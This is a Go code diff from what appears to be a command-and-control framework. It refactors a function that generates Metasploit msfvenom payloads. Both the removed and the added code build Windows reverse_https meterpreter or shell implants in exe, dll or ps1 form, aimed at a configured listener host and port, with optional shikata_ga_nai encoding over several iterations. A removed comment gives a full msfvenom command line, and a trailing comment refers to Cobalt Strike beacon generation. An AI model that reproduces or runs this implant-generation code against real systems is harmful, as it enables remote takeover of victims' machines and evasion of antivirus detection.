@@ -37,34 +37,33 @@ func (ch *C2Handler) GeneratePayload(ctx context.Context, payloadType, format st
 
 // generateMsfPayload uses msfvenom to create Metasploit payload
 func (ch *C2Handler) generateMsfPayload(ctx context.Context, payloadType, format string, encoded bool) ([]byte, string, error) {
-	// Example: msfvenom -p windows/meterpreter/reverse_https LHOST=10.0.0.1 LPORT=443 -f exe > payload.exe
-
 	lhost := ch.config["listener_host"].(string)
 	lport := ch.config["listener_port"].(string)
 
-	msfPayload := fmt.Sprintf("windows/%s/reverse_https", payloadType) // or linux, osx
+	gen := NewMsfvenomGenerator("msfvenom")
 
-	args := []string{
-		"-p", msfPayload,
-		"LHOST=" + lhost,
-		"LPORT=" + lport,
-		"-f", format,
+	// Verify msfvenom installed
+	if err := gen.VerifyMsfvenomInstalled(ctx); err != nil {
+		return nil, "", err
 	}
 
-	if encoded {
-		args = append(args, "-e", "x86/shikata_ga_nai")
-		args = append(args, "-i", "5") // 5 iterations
+	cfg := &PayloadConfig{
+		OS:          "windows",
+		Arch:        "x64",
+		PayloadType: payloadType, // meterpreter, shell, etc
+		Format:      format,       // exe, dll, ps1
+		LHOST:       lhost,
+		LPORT:       lport,
+		Encoded:     encoded,
+		Iterations:  5,
 	}
 
-	cmd := exec.CommandContext(ctx, "msfvenom", args...)
-	output, err := cmd.Output()
+	payload, sha256, err := gen.GeneratePayload(ctx, cfg)
 	if err != nil {
-		return nil, "", fmt.Errorf("msfvenom failed: %w", err)
+		return nil, "", err
 	}
 
-	// TODO: calculate SHA256
-	sha256 := "placeholder"
-	return output, sha256, nil
+	return payload, sha256, nil
 }
 
 // generateBeaconPayload uses Cobalt Strike teamserver API
